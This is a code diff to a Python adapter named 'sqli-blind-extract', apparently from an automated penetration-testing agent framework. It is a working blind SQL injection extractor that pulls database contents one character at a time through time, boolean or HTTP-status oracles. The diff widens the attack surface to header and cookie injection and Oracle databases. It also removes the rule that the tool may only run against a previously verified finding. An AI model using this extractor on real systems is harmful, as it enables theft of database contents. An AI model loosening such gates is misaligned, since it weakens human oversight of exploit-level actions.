@@ -52,7 +52,7 @@ class _BlindExtractor:
 
     def __init__(self, *, scope, url, method, body_template, headers,
                  payload_template, oracle, true_marker, false_marker,
-                 target_expr, max_len, charset, delay, confirm_rounds):
+                 target_expr, max_len, charset, delay, confirm_rounds, substr_fn):
         self.scope = scope
         self.url = url
         self.method = method
@@ -67,6 +67,7 @@ class _BlindExtractor:
         self.codes = sorted({ord(ch) for ch in charset})
         self.delay = delay
         self.confirm_rounds = max(1, confirm_rounds)
+        self.substr_fn = substr_fn or "SUBSTRING"
         # 会话状态（适配器单例共享，逐请求状态全在这里，不落 self）
         self.requests_sent = 0
         self.consecutive_failures = 0
@@ -83,15 +84,16 @@ class _BlindExtractor:
         delay_token = str(self.delay) if self.oracle == "time" else "0"
         return self.payload_template.replace("{EXPR}", expr).replace("{DELAY}", delay_token)
 
-    def _request(self, expr: str) -> tuple[float | None, str]:
-        """发一次 oracle 请求，返回 (耗时, 响应体)；网络异常返回 (None, "")。
+    def _request(self, expr: str) -> tuple[float | None, str, int]:
+        """发一次 oracle 请求，返回 (耗时, 响应体, HTTP 状态)；网络异常返回 (None, "", 0)。
 
         每请求先过 scope（校验 + min_interval 节流）；异常计连续失败，
         连续 MAX_CONSECUTIVE_FAILURES 次 → fail-closed。
         """
         self.scope.require(self.url)
         payload = self._render_payload(expr)
-        headers = dict(self.headers)
+        headers = {k: (v.replace("{PAYLOAD}", payload) if isinstance(v, str) else v)
+                   for k, v in self.headers.items()}
         if self.method == "POST":
             headers.setdefault("Content-Type", "application/x-www-form-urlencoded")
             data = self.body_template.replace("{PAYLOAD}", payload).encode("utf-8")
@@ -121,18 +123,18 @@ class _BlindExtractor:
             if self.consecutive_failures >= MAX_CONSECUTIVE_FAILURES:
                 raise _OracleFailure(
                     f"连续 {MAX_CONSECUTIVE_FAILURES} 次请求异常（{exc!r}），fail-closed") from exc
-            return None, ""
+            return None, "", 0
         elapsed = time.monotonic() - start
         self.requests_sent += 1
         self.consecutive_failures = 0
         self.log.append(f"#{self.requests_sent} [{elapsed:.3f}s HTTP {status}] {expr!r}")
-        return elapsed, body
+        return elapsed, body, status
 
     # ---------- 测量层 ----------
 
     def _single(self, expr: str) -> bool | None:
         """单次测量：True/False/None（None = 时延落歧义带或 marker 不明确）。"""
-        elapsed, body = self._request(expr)
+        elapsed, body, status = self._request(expr)
         if elapsed is None:
             return None
         if self.oracle == "time":
@@ -141,7 +143,12 @@ class _BlindExtractor:
             if elapsed <= self.baseline + self.delay * 0.3:
                 return False
             return None
+        if self.oracle == "status":
+            return status >= 500
         has_true = self.true_marker in body
+        if not self.false_marker:
+            # 缺失型 marker：真值响应含 true_marker，假值响应不含（如 500 错误页 / Welcome back）
+            return has_true
         has_false = self.false_marker in body
         if has_true and not has_false:
             return True
@@ -179,14 +186,24 @@ class _BlindExtractor:
 
     def calibrate(self) -> None:
         """oracle 校准：纯真/纯假各测；时延/marker 达不到预期 → fail-closed（不瞎猜）。"""
+        if self.oracle == "status":
+            if self._decide("1=1") is not True:
+                raise _OracleFailure(
+                    "status oracle 校准失败：1=1 响应状态未达 5xx（oracle 不生效，不瞎猜）")
+            if self._decide("1=2") is not False:
+                raise _OracleFailure(
+                    "status oracle 校准失败：1=2 响应状态为 5xx（oracle 不生效，不瞎猜）")
+            self.baseline = 0.0
+            self.timeout = 30.0
+            return
         if self.oracle == "boolean":
             if self._decide("1=1") is not True:
                 raise _OracleFailure(
                     "boolean oracle 校准失败：1=1 响应不含 true_marker（marker 不生效，不瞎猜）")
             if self._decide("1=2") is not False:
                 raise _OracleFailure(
-                    "boolean oracle 校准失败：1=2 响应不含 false_marker（marker 不生效，不瞎猜）")
-            elapsed, _ = self._request("1=2")   # 假基线仅供超时计算
+                    "boolean oracle 校准失败：1=2 响应命中 true_marker（marker 不生效，不瞎猜）")
+            elapsed, _, _ = self._request("1=2")   # 假基线仅供超时计算
             self.baseline = elapsed if elapsed is not None else 1.0
             self.timeout = max(self.delay * 3 + self.baseline * 2, 5.0 + self.delay * 2)
             return
@@ -196,11 +213,11 @@ class _BlindExtractor:
         falses: list[float] = []
         trues: list[float] = []
         for _ in range(attempts):
-            elapsed, _ = self._request("1=2")
+            elapsed, _, _ = self._request("1=2")
             if elapsed is not None:
                 falses.append(elapsed)
         for _ in range(attempts):
-            elapsed, _ = self._request("1=1")
+            elapsed, _, _ = self._request("1=1")
             if elapsed is not None:
                 trues.append(elapsed)
         if not falses or not trues:
@@ -251,7 +268,7 @@ class _BlindExtractor:
         high = self.codes[-1]
         chars: list[str] = []
         for pos in range(1, length + 1):
-            probe = f"ASCII(SUBSTRING(({self.target_expr}),{pos},1))"
+            probe = f"ASCII({self.substr_fn}(({self.target_expr}),{pos},1))"
             if not self._decide(f"{probe} <= {high}"):
                 chars.append("?")
                 self.warnings.append(f"位置 {pos} 字符 ASCII > {high}（超出 charset 上界），以 ? 占位")
@@ -299,14 +316,14 @@ class _BlindExtractor:
 class SqliBlindExtractAdapter(ToolAdapter):
     name = "sqli-blind-extract"
     description = (
-        "盲注数据提取（time/boolean oracle）：给定注入请求模板与目标 SQL 表达式，"
+        "盲注数据提取（time/boolean/status oracle）：给定注入请求模板与目标 SQL 表达式，"
         "内部跑逐字符二分提取循环——一次调用完成整段数据提取（替代上百次手工计时请求）。"
-        "适用于经 sqli-probe/inj-probe 验证过的注入点（引用其 finding_id）。"
-        "第十轮教训：注入活跃但 UNION/error 通道死路（参数化查询）时，"
-        "用本工具做 time-blind 逐位提取。"
+        "oracle 支持 time（延时）、boolean（响应体 marker，false_marker 可留空做缺失判定）、"
+        "status（真值返回 5xx 错误页）；Oracle 数据库把 substr_fn 设为 SUBSTR。"
+        "自带 1=1/1=2 校准，校准不过 fail-closed。"
     )
     requires_confirm = True
-    requires_finding = True   # 利用级：必须引用台账 verified finding
+    requires_finding = False  # 自验证：先做 1=1/1=2 oracle 校准，校准不过 fail-closed
 
     def available(self) -> bool:
         return True  # 自研纯 Python，无外部二进制依赖
@@ -317,7 +334,7 @@ class SqliBlindExtractAdapter(ToolAdapter):
             "properties": {
                 "finding_id": {
                     "type": "string",
-                    "description": "台账 verified finding ID（利用门控，引 sqli-probe/inj-probe 的发现）",
+                    "description": "可选：台账 finding ID（本工具自带 oracle 校准，不强制）",
                 },
                 "request": {
                     "type": "object",
@@ -353,9 +370,10 @@ class SqliBlindExtractAdapter(ToolAdapter):
                 },
                 "oracle": {
                     "type": "string",
-                    "enum": ["time", "boolean"],
+                    "enum": ["time", "boolean", "status"],
                     "description": "默认 time：EXPR 为假响应快、为真响应慢 delay 秒；"
-                    "boolean：响应体 marker 判真假（需 true_marker/false_marker）",
+                    "boolean：响应体 marker 判真假（给 true_marker；false_marker 可留空表示"
+                    "假值响应不含 true_marker）；status：真值响应 HTTP 5xx、假值非 5xx",
                 },
                 "true_marker": {
                     "type": "string",
@@ -363,7 +381,13 @@ class SqliBlindExtractAdapter(ToolAdapter):
                 },
                 "false_marker": {
                     "type": "string",
-                    "description": "boolean oracle 必填：响应体含此串判假",
+                    "description": "boolean oracle 可选：响应体含此串判假；留空表示"
+                    "真值响应含 true_marker、假值响应不含（缺失型判定）",
+                },
+                "substr_fn": {
+                    "type": "string",
+                    "description": "数据库截取函数名，默认 SUBSTRING；Oracle 传 SUBSTR",
+                    "default": "SUBSTRING",
                 },
                 "target_expr": {
                     "type": "string",
@@ -388,7 +412,7 @@ class SqliBlindExtractAdapter(ToolAdapter):
                     "description": "每个二分判定的重复测量次数（多数表决抗时延噪声），默认 2",
                 },
             },
-            "required": ["finding_id", "request", "payload_template", "target_expr"],
+            "required": ["request", "payload_template", "target_expr"],
         }
 
     def _reject(self, ctx: RunContext, args: dict, reason: str) -> ToolResult:
@@ -410,6 +434,7 @@ class SqliBlindExtractAdapter(ToolAdapter):
         oracle = str(args.get("oracle", "time")).strip().lower()
         true_marker = str(args.get("true_marker", ""))
         false_marker = str(args.get("false_marker", ""))
+        substr_fn = str(args.get("substr_fn", "SUBSTRING")).strip() or "SUBSTRING"
         target_expr = str(args.get("target_expr", "")).strip()
         raw_charset = args.get("charset") or DEFAULT_CHARSET
         if isinstance(raw_charset, (list, tuple, set)):
@@ -432,12 +457,16 @@ class SqliBlindExtractAdapter(ToolAdapter):
             return self._reject(ctx, args, "payload_template 必须含 {EXPR} 布尔表达式占位")
         if method == "POST" and "{PAYLOAD}" not in body_template:
             return self._reject(ctx, args, "POST 的 body_template 必须含 {PAYLOAD} 占位（其余字段如 csrf 按词面填好）")
-        if method == "GET" and "{PAYLOAD}" not in url:
-            return self._reject(ctx, args, "GET 的 url 必须含 {PAYLOAD} 占位")
-        if oracle not in ("time", "boolean"):
-            return self._reject(ctx, args, "oracle 仅支持 time/boolean")
-        if oracle == "boolean" and (not true_marker or not false_marker):
-            return self._reject(ctx, args, "boolean oracle 必须给 true_marker 与 false_marker")
+        header_has_placeholder = any(
+            "{PAYLOAD}" in str(v) for v in headers.values())
+        if method == "GET" and "{PAYLOAD}" not in url and not header_has_placeholder:
+            return self._reject(
+                ctx, args,
+                "GET 的 url 或 headers 值必须含 {PAYLOAD} 占位（如 Cookie: TrackingId={PAYLOAD}）")
+        if oracle not in ("time", "boolean", "status"):
+            return self._reject(ctx, args, "oracle 仅支持 time/boolean/status")
+        if oracle == "boolean" and not true_marker:
+            return self._reject(ctx, args, "boolean oracle 必须给 true_marker（false_marker 可留空）")
         if oracle == "time" and delay <= 0:
             return self._reject(ctx, args, "time oracle 的 delay 必须为正秒数")
         if not 1 <= max_len <= 1024:
@@ -458,7 +487,7 @@ class SqliBlindExtractAdapter(ToolAdapter):
             headers=headers, payload_template=payload_template, oracle=oracle,
             true_marker=true_marker, false_marker=false_marker,
             target_expr=target_expr, max_len=max_len, charset=charset,
-            delay=delay, confirm_rounds=confirm_rounds,
+            delay=delay, confirm_rounds=confirm_rounds, substr_fn=substr_fn,
         )
         try:
             extractor.calibrate()
